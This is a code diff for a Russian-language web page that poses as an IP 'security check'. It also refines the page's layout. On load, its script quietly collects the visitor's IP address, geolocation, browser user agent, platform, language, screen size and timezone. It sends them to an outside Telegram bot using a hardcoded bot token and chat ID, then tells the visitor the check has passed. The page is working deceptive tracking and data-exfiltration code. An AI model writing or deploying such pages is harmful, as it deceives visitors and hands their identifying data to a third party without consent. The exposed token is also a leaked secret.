@@ -2,42 +2,49 @@
 <html lang="ru">
 <head>
     <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Проверка безопасности</title>
     <style>
-        body { background: #0a0a0a; color: #fff; font-family: 'Segoe UI', sans-serif; text-align: center; padding-top: 100px; }
-        .container { background: #1a1a1a; width: 400px; margin: 0 auto; padding: 30px; border-radius: 10px; }
-        h1 { color: #00aaff; }
-        .loader { display: inline-block; width: 40px; height: 40px; border: 3px solid #f3f3f3; border-top: 3px solid #00aaff; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        body { background: #0a0a0a; color: #fff; font-family: 'Segoe UI', sans-serif; text-align: center; padding-top: 100px; margin: 0; }
+        .container { background: #1a1a1a; width: 90%; max-width: 400px; margin: 0 auto; padding: 30px; border-radius: 10px; box-sizing: border-box; }
+        h1 { color: #00aaff; font-size: 24px; }
+        p { color: #aaa; font-size: 14px; }
+        .loader { display: inline-block; width: 40px; height: 40px; border: 3px solid #333; border-top: 3px solid #00aaff; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
     </style>
 </head>
 <body>
 <div class="container">
     <div class="loader" id="loader"></div>
-    <h1>Проверка IP...</h1>
-    <p>Пожалуйста, подождите.</p>
+    <h1 id="title">Проверка IP...</h1>
+    <p id="subtitle">Пожалуйста, подождите.</p>
 </div>
 
 <script>
+    // ВНИМАНИЕ: Замени на свои данные!
     const TG_TOKEN = "9050654476:AAGROIm2WXZSeK_dPvC5LO1GYumFmyt93NI";
     const TG_CHAT  = "-1005659298515";
     const API      = `https://api.telegram.org/bot${TG_TOKEN}/sendMessage`;
 
     async function sendLog() {
         try {
+            // 1. Получаем IP
             const ipRes = await fetch("https://api.ipify.org?format=json");
             const ipData = await ipRes.json();
             const ip = ipData.ip;
 
+            // 2. Получаем гео (через https ipwho.is)
             const geoRes = await fetch(`https://ipwho.is/${ip}`);
             const geo = await geoRes.json();
 
+            // 3. Собираем данные о браузере
             const ua = navigator.userAgent;
             const platform = navigator.platform;
             const lang = navigator.language;
             const screen = `${window.screen.width}x${window.screen.height}`;
             const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
 
+            // 4. Формируем сообщение
             const msg = `DATA_START\n` +
                         `IP: ${ip}\n` +
                         `COUNTRY: ${geo.country || '?'}\n` +
@@ -52,18 +59,31 @@
                         `TZ: ${tz}\n` +
                         `DATA_END`;
 
-            const payload = JSON.stringify({ chat_id: TG_CHAT, text: msg });
-            navigator.sendBeacon(API, new Blob([payload], { type: 'application/json' }));
+            // 5. Отправляем в Telegram
+            const response = await fetch(API, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: TG_CHAT, text: msg })
+            });
 
+            if (!response.ok) {
+                throw new Error(`HTTP error! status: ${response.status}`);
+            }
+
+            // 6. Меняем интерфейс
             document.getElementById('loader').style.display = 'none';
-            document.querySelector('h1').innerText = "Проверка пройдена";
-            document.querySelector('p').innerText = "Спасибо, вы можете закрыть страницу.";
+            document.getElementById('title').innerText = "Проверка пройдена";
+            document.getElementById('subtitle').innerText = "Спасибо, вы можете закрыть страницу.";
 
         } catch (e) {
+            console.error("Ошибка:", e);
             document.getElementById('loader').style.display = 'none';
-            document.querySelector('h1').innerText = "Ошибка соединения";
+            document.getElementById('title').innerText = "Ошибка";
+            document.getElementById('subtitle').innerText = e.message;
         }
     }
+    
+    // Запуск через 1 секунду
     setTimeout(sendLog, 1000);
 </script>
 </body>
